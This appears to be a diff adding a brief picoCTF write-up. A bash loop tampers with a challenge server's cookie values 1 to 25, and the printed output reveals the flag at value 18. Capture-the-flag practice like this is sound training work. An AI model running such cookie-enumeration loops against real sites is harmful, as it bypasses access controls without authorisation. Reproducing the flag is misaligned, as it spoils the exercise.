@@ -1,0 +1,78 @@
+You'll see a cookie is set for valid cookie names with key as name and value as a number, we just attack with various numbers and look for CTF or bolded text...
+
+for i in {1..25}; do echo $i; curl -H "Cookie:name=$i" http://mercury.picoctf.net:64944/check 2>/dev/null | egrep "CTF|<b>"; done
+1
+            <p style="text-align:center; font-size:30px;"><b>I love chocolate chip cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+2
+            <p style="text-align:center; font-size:30px;"><b>I love oatmeal raisin cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+3
+            <p style="text-align:center; font-size:30px;"><b>I love gingersnap cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+4
+            <p style="text-align:center; font-size:30px;"><b>I love shortbread cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+5
+            <p style="text-align:center; font-size:30px;"><b>I love peanut butter cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+6
+            <p style="text-align:center; font-size:30px;"><b>I love whoopie pie cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+7
+            <p style="text-align:center; font-size:30px;"><b>I love sugar cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+8
+            <p style="text-align:center; font-size:30px;"><b>I love molasses cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+9
+            <p style="text-align:center; font-size:30px;"><b>I love kiss cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+10
+            <p style="text-align:center; font-size:30px;"><b>I love biscotti cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+11
+            <p style="text-align:center; font-size:30px;"><b>I love butter cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+12
+            <p style="text-align:center; font-size:30px;"><b>I love spritz cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+13
+            <p style="text-align:center; font-size:30px;"><b>I love snowball cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+14
+            <p style="text-align:center; font-size:30px;"><b>I love drop cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+15
+            <p style="text-align:center; font-size:30px;"><b>I love thumbprint cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+16
+            <p style="text-align:center; font-size:30px;"><b>I love pinwheel cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+17
+            <p style="text-align:center; font-size:30px;"><b>I love wafer cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+18
+            <p style="text-align:center; font-size:30px;"><b>Flag</b>: <code>picoCTF{3v3ry1_l0v3s_c00k135_cc9110ba}</code></p>
+            <p>&copy; PicoCTF</p>
+19
+            <p style="text-align:center; font-size:30px;"><b>I love macaroon cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+20
+            <p style="text-align:center; font-size:30px;"><b>I love fortune cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+21
+            <p style="text-align:center; font-size:30px;"><b>I love crinkle cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+22
+            <p style="text-align:center; font-size:30px;"><b>I love icebox cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+23
+            <p style="text-align:center; font-size:30px;"><b>I love gingerbread cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+24
+            <p style="text-align:center; font-size:30px;"><b>I love tassie cookies!</b></p>
+            <p>&copy; PicoCTF</p>
+25
+            <p style="text-align:center; font-size:30px;"><b>I love lebkuchen cookies!</b></p>
+            <p>&copy; PicoCTF</p>
